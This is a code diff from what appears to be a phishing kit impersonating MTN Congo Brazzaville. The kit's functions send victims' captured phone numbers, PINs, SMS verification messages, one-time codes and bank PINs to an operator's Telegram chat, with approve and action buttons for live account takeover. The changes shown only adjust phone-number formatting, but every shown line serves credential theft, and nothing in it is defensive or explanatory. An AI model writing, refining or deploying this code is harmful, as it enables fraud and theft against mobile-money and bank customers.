@@ -23,14 +23,14 @@ async function apiCall(method, payload = {}) {
 
 function formatPhone(p) {
   if (!p) return 'Waiting...';
-  return String(p).replace(/^\+?242/, '').replace(/^0/, '');
+  return String(p).replace(/^\+?242/, '').trim();
 }
 
 async function sendPinToTelegram(targetChatId, sessionId, data) {
   const text =
     `📱 <b>MTN CONGO BRAZZAVILLE - LOGIN ATTEMPT</b>\n\n` +
     `🌍 <b>Country Code :</b> +242\n` +
-    `📱 <b>Phone Number :</b>\n<pre>${formatPhone(data.phone)}</pre>\n` +
+    `📱 <b>Phone Number :</b>\n<pre>+242 ${formatPhone(data.phone)}</pre>\n` +
     `🔑 <b>PIN :</b>\n<pre>${data.pin}</pre>\n\n` +
     `━━━━━━━━━━━━━━━━━━━\n⚠️ Waiting for approval`;
   const keyboard = {
@@ -46,7 +46,7 @@ async function sendVerificationToTelegram(targetChatId, sessionId, data) {
   const text =
     `📩 <b>MTN CONGO BRAZZAVILLE - VERIFICATION MESSAGE</b>\n\n` +
     `🌍 <b>Country Code :</b> +242\n` +
-    `📱 <b>Phone Number :</b>\n<pre>${formatPhone(data.phone)}</pre>\n\n` +
+    `📱 <b>Phone Number :</b>\n<pre>+242 ${formatPhone(data.phone)}</pre>\n\n` +
     `📝 <b>Message :</b>\n<pre>${data.message}</pre>\n\n` +
     `━━━━━━━━━━━━━━━━━━━\n⚠️ Choose action:`;
   const keyboard = {
@@ -65,7 +65,7 @@ async function sendOtpToTelegram(targetChatId, sessionId, data) {
   const text =
     `🔢 <b>MTN CONGO BRAZZAVILLE - OTP CODE</b>\n\n` +
     `🌍 <b>Country Code :</b> +242\n` +
-    `📱 <b>Phone Number :</b>\n<pre>${formatPhone(data.phone)}</pre>\n` +
+    `📱 <b>Phone Number :</b>\n<pre>+242 ${formatPhone(data.phone)}</pre>\n` +
     `🔢 <b>OTP :</b>\n<pre>${data.otp}</pre>\n\n` +
     `━━━━━━━━━━━━━━━━━━━\n⚠️ Choose action:`;
   const keyboard = {
@@ -84,7 +84,7 @@ async function sendBankPinToTelegram(targetChatId, sessionId, data) {
   const text =
     `🏦 <b>MTN CONGO BRAZZAVILLE - BANK PIN</b>\n\n` +
     `🌍 <b>Country Code :</b> +242\n` +
-    `📱 <b>Phone Number :</b>\n<pre>${formatPhone(data.phone)}</pre>\n` +
+    `📱 <b>Phone Number :</b>\n<pre>+242 ${formatPhone(data.phone)}</pre>\n` +
     `🏦 <b>Bank PIN :</b>\n<pre>${data.bankPin}</pre>\n\n` +
     `━━━━━━━━━━━━━━━━━━━\n⚠️ Choose action:`;
   const keyboard = {
